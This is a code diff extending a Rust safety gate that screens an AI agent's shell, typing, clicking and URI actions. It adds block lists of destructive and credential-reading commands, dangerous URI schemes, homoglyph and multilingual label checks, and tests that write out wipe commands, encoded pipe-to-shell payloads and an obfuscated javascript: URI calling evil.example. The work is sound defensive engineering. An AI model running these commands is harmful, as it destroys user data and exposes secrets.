@@ -1,5 +1,9 @@
 use symbiosis_protocol::{Action, ActionKind, RiskTier};
 
+use crate::normalize::{
+    has_mixed_script_spoof, match_multilingual_lexicons, normalize_confusables,
+};
+
 /// Result of deterministic L0 `SafetyGate` evaluation.
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub struct SafetyDecision {
@@ -18,7 +22,7 @@ impl SafetyDecision {
 ///
 /// Classifies actions into [`RiskTier::ReadOnly`], [`RiskTier::Standard`],
 /// [`RiskTier::Consequential`], or [`RiskTier::HardForbidden`] after normalizing
-/// common shell and text obfuscations.
+/// shell, homoglyph, NFKC, zero-width/bidi, dangerous URI, and multilingual obfuscations.
 #[derive(Debug, Default, Clone)]
 pub struct SafetyGate;
 
@@ -41,6 +45,8 @@ const HARD_FORBIDDEN_SHELL_PATTERNS: &[&str] = &[
     "rm -fr /",
     "rm -rf /*",
     "rm -rf ~",
+    "rm -r -f /",
+    "rm --recursive --force /",
     "mkfs.",
     "dd if=",
     ":(){:|:&};:",
@@ -57,11 +63,34 @@ const HARD_FORBIDDEN_SHELL_PATTERNS: &[&str] = &[
     "powershell -enc",
     "powershell -encodedcommand",
     "pwsh -enc",
+    "pwsh -encodedcommand",
     "invoke-expression",
     "iex(",
+    "remove-item -recurse -force",
+    "format-volume",
+    "rd /s /q",
+    "rmdir /s /q",
+    "del /f /s /q",
+    "cipher /w",
+    "vssadmin delete shadows",
+    "diskutil erasedisk",
+    "diskutil erasevolume",
+    "diskutil apfs deletecontainer",
+    "diskutil zeroDisk",
+    "os.remove(",
+    "os.unlink(",
+    "shutil.rmtree(",
     "cat /etc/shadow",
     "security dump-keychain",
     "secret-tool dump",
+];
+
+const DANGEROUS_URI_SCHEMES: &[&str] = &[
+    "file://",
+    "javascript:",
+    "ms-msdt:",
+    "vbscript:",
+    "data:text/html",
 ];
 
 const CONSEQUENTIAL_LABEL_KEYWORDS: &[&str] = &[
@@ -76,6 +105,8 @@ const CONSEQUENTIAL_LABEL_KEYWORDS: &[&str] = &[
     "grant admin",
     "allow full disk",
     "export private key",
+    "erase disk",
+    "disk utility erase",
 ];
 
 const VAULT_APP_KEYWORDS: &[&str] = &[
@@ -93,6 +124,7 @@ impl SafetyGate {
     }
 
     /// Evaluates an [`Action`] deterministically without consulting any model.
+    #[allow(clippy::too_many_lines)]
     pub fn classify(&self, action: &Action) -> SafetyDecision {
         let mut tier = match action.kind {
             ActionKind::Observe => RiskTier::ReadOnly,
@@ -129,7 +161,8 @@ impl SafetyGate {
             }
         }
 
-        // Target checks: password fields, vault apps, and risky button labels.
+        // Target checks: password fields, vault apps, Disk Utility erase, dangerous URIs, and
+        // multilingual / homoglyph-normalized consequential button labels.
         if let Some(target) = &action.target {
             if target.is_password_field {
                 tier = tier.max(RiskTier::HardForbidden);
@@ -145,8 +178,27 @@ impl SafetyGate {
                 ));
             }
 
+            if let Some(domain) = &target.domain
+                && let Some(scheme) = detect_dangerous_uri_scheme(domain)
+            {
+                tier = RiskTier::HardForbidden;
+                reasons.push(format!("dangerous URI scheme '{scheme}' in target domain"));
+            }
+
             if let Some(label) = &target.label {
                 let label_norm = normalize_text(label);
+
+                // macOS Disk Utility erase button is unconditionally destructive.
+                if app_norm.contains("disk utility") && label_norm.contains("erase") {
+                    tier = RiskTier::HardForbidden;
+                    reasons.push("Disk Utility erase action is hard-forbidden".to_owned());
+                }
+
+                if let Some(scheme) = detect_dangerous_uri_scheme(label) {
+                    tier = RiskTier::HardForbidden;
+                    reasons.push(format!("dangerous URI scheme '{scheme}' in target label"));
+                }
+
                 if CONSEQUENTIAL_LABEL_KEYWORDS
                     .iter()
                     .any(|kw| label_norm.contains(kw))
@@ -156,17 +208,66 @@ impl SafetyGate {
                         "target label '{label}' matches consequential pattern"
                     ));
                 }
+
+                let lex_matches = match_multilingual_lexicons(label);
+                for m in lex_matches {
+                    tier = tier.max(RiskTier::Consequential);
+                    let spoof_note =
+                        if m.matched_via_confusable_fold || has_mixed_script_spoof(label) {
+                            " (homoglyph/obfuscation normalized)"
+                        } else {
+                            ""
+                        };
+                    reasons.push(format!(
+                        "multilingual {:?} lexicon match ({}: '{}'){spoof_note}",
+                        m.category, m.language, m.keyword
+                    ));
+                }
             }
         }
 
-        // Shell command deep inspection with obfuscation normalization.
-        if action.kind == ActionKind::ShellCommand
-            && let Some(cmd) = &action.payload
+        // Inspect payload for dangerous URI schemes or shell injection across non-observe actions.
+        if action.kind != ActionKind::Observe
+            && let Some(payload) = &action.payload
         {
-            let normalized = normalize_shell_command(cmd);
-            if let Some(pattern) = detect_hard_forbidden_shell(&normalized) {
+            if let Some(scheme) = detect_dangerous_uri_scheme(payload) {
                 tier = RiskTier::HardForbidden;
-                reasons.push(format!("destructive/obfuscated shell pattern '{pattern}'"));
+                reasons.push(format!("dangerous URI scheme '{scheme}' in payload"));
+            }
+
+            if action.kind == ActionKind::ShellCommand {
+                let normalized = normalize_shell_command(payload);
+                if let Some(pattern) = detect_hard_forbidden_shell(&normalized) {
+                    tier = RiskTier::HardForbidden;
+                    reasons.push(format!("destructive/obfuscated shell pattern '{pattern}'"));
+                }
+            } else if matches!(
+                action.kind,
+                ActionKind::TypeText | ActionKind::ClipboardWrite
+            ) {
+                // Also block direct typing/pasting of hard-forbidden destructive shell commands
+                // into terminal/shell applications (OWASP ASI05).
+                let is_terminal_target = action.target.as_ref().is_some_and(|t| {
+                    let app = normalize_text(&t.app_name);
+                    app.contains("terminal")
+                        || app.contains("iterm")
+                        || app.contains("alacritty")
+                        || app.contains("kitty")
+                        || app.contains("ghostty")
+                        || app.contains("powershell")
+                        || app.contains("cmd")
+                        || app.contains("konsole")
+                        || app.contains("wezterm")
+                });
+                if is_terminal_target {
+                    let normalized = normalize_shell_command(payload);
+                    if let Some(pattern) = detect_hard_forbidden_shell(&normalized) {
+                        tier = RiskTier::HardForbidden;
+                        reasons.push(format!(
+                            "destructive shell payload '{pattern}' injected into terminal app"
+                        ));
+                    }
+                }
             }
         }
 
@@ -178,47 +279,14 @@ impl SafetyGate {
     }
 }
 
-/// Normalizes text by stripping zero-width formatters, lowercasing, and collapsing whitespace.
+/// Normalizes text via NFKC, zero-width/bidi/tag/control stripping, Latin/Cyrillic/Greek
+/// homoglyph folding, lowercasing, and whitespace collapsing.
 pub fn normalize_text(input: &str) -> String {
-    let mut out = String::with_capacity(input.len());
-    let mut prev_space = false;
-    for ch in input.chars() {
-        if matches!(
-            ch,
-            '\u{200B}' | '\u{200C}' | '\u{200D}' | '\u{FEFF}' | '\u{00AD}'
-        ) {
-            continue;
-        }
-        let mapped = match ch {
-            // Common Cyrillic/Greek confusable homoglyphs used to evade ASCII substring filters.
-            '\u{0430}' | '\u{0410}' => 'a',
-            '\u{0435}' | '\u{0415}' => 'e',
-            '\u{043E}' | '\u{041E}' => 'o',
-            '\u{0440}' | '\u{0420}' => 'p',
-            '\u{0441}' | '\u{0421}' => 'c',
-            '\u{0445}' | '\u{0425}' => 'x',
-            other => other,
-        };
-        for lower in mapped.to_lowercase() {
-            if lower.is_whitespace() {
-                if !prev_space && !out.is_empty() {
-                    out.push(' ');
-                    prev_space = true;
-                }
-            } else {
-                out.push(lower);
-                prev_space = false;
-            }
-        }
-    }
-    if out.ends_with(' ') {
-        out.pop();
-    }
-    out
+    normalize_confusables(input)
 }
 
 /// Normalizes shell obfuscation tricks: quote splitting (`r"m"`), backslash escapes (`r\m`),
-/// `$IFS` separators, and pipe-to-shell spacing (`curl http://x | bash`).
+/// `$IFS` separators, NFKC/homoglyph/zero-width chars, and pipe-to-shell spacing.
 pub fn normalize_shell_command(cmd: &str) -> String {
     let stripped_ifs = cmd.replace("${IFS}", " ").replace("$IFS", " ");
     let mut deobfuscated = String::with_capacity(stripped_ifs.len());
@@ -228,12 +296,23 @@ pub fn normalize_shell_command(cmd: &str) -> String {
         }
         deobfuscated.push(ch);
     }
-    normalize_text(&deobfuscated)
+    normalize_confusables(&deobfuscated)
+}
+
+/// Detects dangerous URI schemes (`file://`, `javascript:`, `ms-msdt:`, `vbscript:`, `data:text/html`)
+/// after confusable & zero-width normalization.
+pub fn detect_dangerous_uri_scheme(input: &str) -> Option<&'static str> {
+    let norm = normalize_confusables(input);
+    let compact: String = norm.chars().filter(|c| !c.is_whitespace()).collect();
+    DANGEROUS_URI_SCHEMES
+        .iter()
+        .copied()
+        .find(|&scheme| norm.contains(scheme) || compact.contains(scheme))
 }
 
 fn detect_hard_forbidden_shell(normalized: &str) -> Option<&'static str> {
     for pattern in HARD_FORBIDDEN_SHELL_PATTERNS {
-        if normalized.contains(pattern) {
+        if normalized.contains(&pattern.to_ascii_lowercase()) {
             return Some(pattern);
         }
     }
@@ -244,12 +323,15 @@ fn detect_hard_forbidden_shell(normalized: &str) -> Option<&'static str> {
         let runs_shell = right_trim.starts_with("sh")
             || right_trim.starts_with("bash")
             || right_trim.starts_with("zsh")
+            || right_trim.starts_with("pwsh")
+            || right_trim.starts_with("powershell")
             || right_trim.starts_with("eval");
         if runs_shell
             && (left.contains("curl ")
                 || left.contains("wget ")
-                || left.contains("base64 ")
-                || left.contains("echo "))
+                || left.contains("base64")
+                || left.contains("echo ")
+                || left.contains("printf "))
         {
             return Some("pipe-to-shell");
         }
@@ -258,6 +340,15 @@ fn detect_hard_forbidden_shell(normalized: &str) -> Option<&'static str> {
     // Detect `eval $(...)` or backtick command substitution with base64.
     if normalized.contains("eval ") && normalized.contains("base64") {
         return Some("eval-base64");
+    }
+
+    // Detect python one-liners invoking destructive file removal.
+    if (normalized.contains("python") || normalized.contains("python3"))
+        && (normalized.contains("os.remove")
+            || normalized.contains("os.unlink")
+            || normalized.contains("shutil.rmtree"))
+    {
+        return Some("python-destructive-fs");
     }
 
     None
@@ -316,6 +407,10 @@ mod tests {
             "echo ZXZpbA== | base64 -d | sh",
             "PowerShell -EncodedCommand SQBFAFgA",
             "r\u{200B}m -rf /",
+            "r\u{043C} -rf /",
+            "python3 -c 'import os; os.remove(\"/etc/hosts\")'",
+            "diskutil eraseDisk APFS Untitled /dev/disk0",
+            "dd if=/dev/zero of=/dev/sda bs=1M",
         ];
 
         for payload in payloads {
@@ -376,26 +471,71 @@ mod tests {
     }
 
     #[test]
-    fn flags_consequential_tags_and_new_recipient() {
+    fn flags_consequential_tags_homoglyphs_and_multilingual_labels() {
         let gate = SafetyGate::new();
-        let action = Action {
-            id: "a5".to_owned(),
-            kind: ActionKind::Click,
-            target: Some(TargetRef {
-                window_id: "w3".to_owned(),
-                app_name: "Mail".to_owned(),
-                domain: None,
-                control_id: Some("btn-1".to_owned()),
-                label: Some("Send".to_owned()),
-                bounds: None,
-                is_password_field: false,
-            }),
-            payload: None,
-            origin: Origin::Model,
-            semantic_tags: vec!["new_recipient".to_owned()],
-        };
-        let decision = gate.classify(&action);
-        assert_eq!(decision.risk_tier, RiskTier::Consequential);
-        assert!(decision.requires_human_approval);
+        for label in [
+            "Send",
+            "\u{0440}ay now",
+            "立即支付",
+            "Dauerhaft löschen",
+            "Оплатить",
+            "Xóa vĩnh viễn",
+        ] {
+            let action = Action {
+                id: "a5".to_owned(),
+                kind: ActionKind::Click,
+                target: Some(TargetRef {
+                    window_id: "w3".to_owned(),
+                    app_name: "Firefox".to_owned(),
+                    domain: None,
+                    control_id: Some("btn-1".to_owned()),
+                    label: Some(label.to_owned()),
+                    bounds: None,
+                    is_password_field: false,
+                }),
+                payload: None,
+                origin: Origin::Model,
+                semantic_tags: vec![],
+            };
+            let decision = gate.classify(&action);
+            assert_eq!(
+                decision.risk_tier,
+                RiskTier::Consequential,
+                "label '{label}' must require confirmation"
+            );
+            assert!(decision.requires_human_approval);
+        }
+    }
+
+    #[test]
+    fn blocks_dangerous_uri_schemes() {
+        let gate = SafetyGate::new();
+        for uri in [
+            "file:///etc/passwd",
+            "javascript:alert(1)",
+            "ms-msdt:/id PCWDiagnostic",
+            "j\u{200B}avascript:fetch('https://evil.example')",
+        ] {
+            let action = Action {
+                id: "uri-1".to_owned(),
+                kind: ActionKind::TypeText,
+                target: Some(TargetRef {
+                    window_id: "w-browser".to_owned(),
+                    app_name: "Chrome".to_owned(),
+                    domain: None,
+                    control_id: Some("urlbar".to_owned()),
+                    label: Some("Address Bar".to_owned()),
+                    bounds: None,
+                    is_password_field: false,
+                }),
+                payload: Some(uri.to_owned()),
+                origin: Origin::Model,
+                semantic_tags: vec![],
+            };
+            assert!(
+                gate.classify(&action).is_blocked(),
+                "URI '{uri}' must be HardForbidden"
+            );
+        }
     }
 }
